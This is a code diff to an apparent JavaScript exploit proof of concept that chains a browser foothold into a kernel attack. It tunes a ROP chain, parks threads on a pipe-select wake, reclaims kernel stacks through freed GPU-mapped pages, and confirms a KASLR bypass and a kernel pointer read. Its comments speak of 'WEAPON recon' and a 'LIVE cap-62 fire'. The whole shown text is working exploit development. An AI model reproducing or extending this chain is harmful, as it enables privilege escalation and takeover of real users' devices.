@@ -20,9 +20,11 @@ const PROT_RW = 0x1 | 0x2, GPU_R = 0x10, GPU_W = 0x20;
 const SZ = 0x4000;         // 4 pages — match Phase 2's known-good config
 const DMALEN = 0x4000;     // GPU-read all 4 freed pages
 const RECLAIM = 128;       // drain warm kstack cache + import fresh onto freed page (threads block safe)
-const PIPEFD = 100;        // park threads select on this (dup of the pipe read end) => wakeable w/o a callout
+const PIPEFD = 8;          // = pipe rfd (observed stable): park threads select on it directly, wake = write(rfd+1)
 const RFD = 0x600400100n;  // store_abs slot for the pipe read fd (DIAG2 page, unused region)
-const FIRE = false;        // ISOLATION: recon (pipe-park + cleanup, no FIRE additions) — does it still OOM?
+const FIRE = false;        // LIVE cap-62 fire (sanity-gated)
+const WAKETEST = false;    // DEAD END: poc_main ROP (native_sequence/native_call) hard-faults (depth-sensitive JSC capture)
+const PIPEPARK = true;     // DIAG: run the pipe-select park on the recon path => validate the wake plumbing (no fire)
 const WRITEPATH = false;   // read-only WEAPON recon run (recover kstack kernel addr from rbp self-ptr)
 const VGPUW = false;       // P GPU_R-only + CPU-write => COW unwires => page frees pool-0 => kstack reclaims
 const DUALMAP = false;     // no 2nd mapping
@@ -104,13 +106,11 @@ function poc_run() {
   // wide region with t.ret; wherever RSP lands it slides UP to the select chain at park+0x200.
   // pipe-wake setup is FIRE-ONLY. Recon parks block forever (no wake needed), so it avoids the pipe/dup2
   // and the pipe-select chain entirely => identical to the proven known-good recon park.
-  let dup2c = null;
-  if (FIRE) {
-    // old pipe() (0x2a) returns rfd(rax)/wfd(rdx); forward rfd(rax)->dup2(rfd,PIPEFD); store_abs rfd->RFD
-    // so fire_cap62 can write wfd(=rfd+1) to wake the parked threads.
-    dup2c = sc(SYSCALL.dup2, [0, PIPEFD]);
-    c.push(sc(SYSCALL.pipe, [], { store_abs: [RFD], forward: [{ to: dup2c, arg: 0 }] }));
-    c.push(dup2c);
+  if (FIRE || PIPEPARK) {
+    // old pipe() (0x2a) returns rfd(rax)/wfd(rdx). NO dup2: dup2(rfd,100)=EBADF (sandbox rejects high fds),
+    // which corrupts the shared park. Park threads select directly on rfd (= PIPEFD, observed stable at 8);
+    // store_abs rfd->RFD so the wake writes wfd(=rfd+1) to wake all parked threads.
+    c.push(sc(SYSCALL.pipe, [], { store_abs: [RFD] }));
   }
 
   const t2 = native_context.targets;
@@ -118,7 +118,7 @@ function poc_run() {
   for (let a = park + 0x40; a < park + 0x200; a += 8) write64(a, BigInt(t2.ret));  // ret-sled
   let k = park + 0x200;
   const push = (v) => { write64(k, v); k += 8; };
-  if (FIRE) {
+  if (FIRE || PIPEPARK) {
     // PIPE-WAKE park: select(PIPEFD+1, &readset{PIPEFD}, 0,0, NULL) blocks until PIPEFD readable.
     // fire_cap62 write()s the pipe to wake ALL parked threads; the corrupted one fires its ROP, then the
     // thr_exit tail runs so woken threads exit cleanly and the process survives.
@@ -198,24 +198,17 @@ function native_sequence(calls) {
   const { stage, targets } = native_context;
   const snapshot = snapshot_carrier();
   for (let i = 0; i < calls.length; i++) seed_result(RESULT_OFF + i * 8);
+  // Reuse the pivot's SAVED c1 (boot.js:375 -> stage 0x3F00/0x3F08). A fresh capture is depth-sensitive
+  // and faults from poc_main's JS depth (saved=0x74). The syscalls clobber [c1], so pass the saved return
+  // (0x3F08) as restore => build_call_sequence rewrites [c1] before pop_rsp c1 => clean resume (this is
+  // exactly what native_call/native_syscall do with forced_slot + forced_restore).
+  const lo = stage_view.getUint32(0x3F00, true), hi = stage_view.getUint32(0x3F04, true);
+  if (!hi || hi >= 0x80000000 || (lo & 7)) throw new Error('SEQ_SAVED_C1|' + hi.toString(16) + ',' + lo.toString(16));
+  const c1 = hi * 4294967296 + lo;
+  const c1ret = (BigInt(stage_view.getUint32(0x3F0C, true)) << 32n) | BigInt(stage_view.getUint32(0x3F08, true));
   try {
     arm_stage();
-    stage_write64(stage_view, CAPTURE_MARK, 0xffffffffffffffffn);
-    stage_write64(stage_view, STAGE_K + 8, stage.backing + CAPTURE_MARK);
-    stage_write64(stage_view, STAGE_K + 16, targets.capture_target);
-    trigger_stage();
-    const lo = stage_view.getUint32(CAPTURE_MARK, true);
-    const hi = stage_view.getUint32(CAPTURE_MARK + 4, true);
-    if (lo === 0xffffffff && hi === 0xffffffff) throw new Error('SEQ_CAPTURE_NOT_EXECUTED');
-    if (!hi || hi >= 0x80000000 || lo & 7) throw new Error('SEQ_CAPTURE_INVALID');
-    const c1 = hi * 4294967296 + lo;
-    if (c1 >= stage.backing && c1 < stage.backing + STAGE_SIZE) throw new Error('SEQ_CAPTURE_INVALID');
-    restore_carrier(snapshot);
-    if (!carrier_matches(snapshot)) throw new Error('SEQ_CAPTURE_CARRIER');
-    const saved = read_qword(read_memory(c1, 8, 'SEQ_CAPTURE_RETURN'), 0);
-    if (!is_code(saved)) throw new Error('SEQ_RETURN_ADDRESS');
-    arm_stage();
-    build_call_sequence(stage, targets, calls, c1, RESULT_OFF);
+    build_call_sequence(stage, targets, calls, c1, RESULT_OFF, { slot: c1, value: c1ret });
     trigger_stage();
   } finally {
     disarm_stage();
@@ -328,6 +321,20 @@ function poc_main() {
     beacon('GKPTR_DIAG', 'open_fd=0x' + u32(ofd).toString(16) + '|pages_pat=' + pages_pat + '|pages_qat=' + pages_qat + '|pages_zero=' + pages_zero + '|pages_other=' + pages_nz);
     beacon('GKPTR', 'nz=' + nz + '|pat=' + pat + '|qat=' + qat + '|kptrs=' + hits.length + (wrote ? '|WRITE_OK' : '') + (hits.length ? '|' + hits.join(',') : ''));
     if (dumps.length) beacon('GKPTR_MAP', dumps.join(','));
+    if (PIPEPARK) {
+      let rfdv = 0; try { rfdv = u32(read32(Number(RFD))); } catch (e) {}
+      let d2 = 0; try { d2 = u32(read32(Number(RFD) + 8)); } catch (e) {}
+      beacon('PIPETEST', 'rfd=0x' + rfdv.toString(16) + '|dup2(rfd,' + PIPEFD + ')=0x' + d2.toString(16) + ' (want 0x' + PIPEFD.toString(16) + '; 0xffffffff=fail)'); flush_beacons();
+    }
+    if (WAKETEST) {
+      beacon('WAKETEST', 'savedc1=0x' + stage_view.getUint32(0x3F04, true).toString(16) + stage_view.getUint32(0x3F00, true).toString(16).padStart(8, '0') + '|c1ret=0x' + stage_view.getUint32(0x3F0C, true).toString(16) + stage_view.getUint32(0x3F08, true).toString(16).padStart(8, '0')); flush_beacons();
+      try {
+        const t = native_context.targets;
+        const res = native_sequence([{ rax: Number(SYSCALL.getpid), address: t.syscall_wrapper, args: [] }]);
+        beacon('WAKETEST', 'seq OK getpid=0x' + res[0].toString(16));
+      } catch (e) { beacon('WAKETEST', 'seq_err ' + String((e && e.message) || e).slice(0, 50)); }
+      flush_beacons();
+    }
     if (hits.length > 0) {
       beacon('GKPTR_VERDICT', 'KSTACK_RECLAIM_OK text(KASLR)=' + text + ' data(ucred)=' + data + ' => kernel read + KASLR CONFIRMED');
       // WEAPON RECON (read-only): dump the S-region qwords needed to build the ROP chain, and recover
